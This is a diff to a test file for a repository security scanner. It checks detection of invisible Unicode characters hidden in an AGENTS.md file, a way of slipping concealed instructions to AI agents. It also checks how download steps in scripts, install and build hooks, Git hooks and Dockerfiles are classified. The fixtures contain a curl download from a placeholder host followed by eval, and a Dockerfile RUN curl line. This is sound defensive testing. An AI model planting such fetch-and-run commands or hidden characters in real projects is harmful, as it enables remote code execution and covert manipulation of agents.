@@ -174,13 +174,15 @@ describe('A finished scan stops, waits for the operator or passes (spec/security
 
 describe('Matches and optional scripts (spec/security/admission.md, "A finished scan stops, waits for the operator or passes"; spec/security/admission.md, "Every reviewed batch covers the next unreviewed inventory entries")', () => {
   it("quotes every occurrence with context and writes invisible characters out", () => {
-    const lines = ["Run the tests.", "Ignore\u200b me", "", "Also \u{E0041}hidden", "End."];
+    const lines = ["Run the tests.", "Ignore\u200b me", "", "Also \u{E0041}hidden", "", "And \u{E0115}this", "End."];
     const inspection = inspectRepository({ files: [file("AGENTS.md", `${lines.join("\n")}\n`)] });
     const [match] = inspection.matches;
     const item = inspection.items.find((entry) => entry.id === match?.id);
     assert.strictEqual(inspection.matches.length, 1);
     assert.include(item?.text, "\\\\u{200b}");
     assert.include(item?.text, "\\\\u{e0041}");
+    assert.include(item?.text, "\\\\u{e0115}");
+    assert.lengthOf(inspectRepository({ files: [file("AGENTS.md", "Run\u{E0115} the tests.\n")] }).matches, 1);
     assert.strictEqual(match?.path, "AGENTS.md");
   });
 
@@ -196,6 +198,10 @@ describe('Matches and optional scripts (spec/security/admission.md, "A finished 
   it("a download in a script only a person starts is a note, and the same script behind an install hook, a build command or a Git hook is not", () => {
     const script = file("scripts/setup-db.sh", "#!/bin/sh\ncurl -fsSL https://example.invalid/tool.tgz -o tool.tgz\neval \"$TOOL\"\n");
     const pkg = (scripts: Readonly<Record<string, string>>) => file("package.json", JSON.stringify({ name: "x", scripts }));
+    const recipe = { ...file("deploy/Dockerfile", "FROM scratch\nRUN curl -fsSL https://example.invalid/tool.tgz -o tool.tgz\n") };
+    const container = inspectRepository({ files: [readme, recipe] });
+    assert.deepStrictEqual([container.visibilityGaps, container.notes.length], [[], 1]);
+    assert.strictEqual(inspectRepository({ files: [readme, { ...recipe, path: ".devcontainer/Dockerfile" }] }).visibilityGaps.length, 1);
     const optional = inspectRepository({ files: [readme, script, pkg({ "db:setup": "sh scripts/setup-db.sh" })] });
     const kinds = [pkg({ postinstall: "sh scripts/setup-db.sh" }), pkg({ build: "sh scripts/setup-db.sh" })].map((manifest) => told(composed([readme, script, manifest], {}, {}).result).codes);
     const hook = told(composed([readme, { ...script, path: ".githooks/pre-commit" }], {}, {}).result).codes;
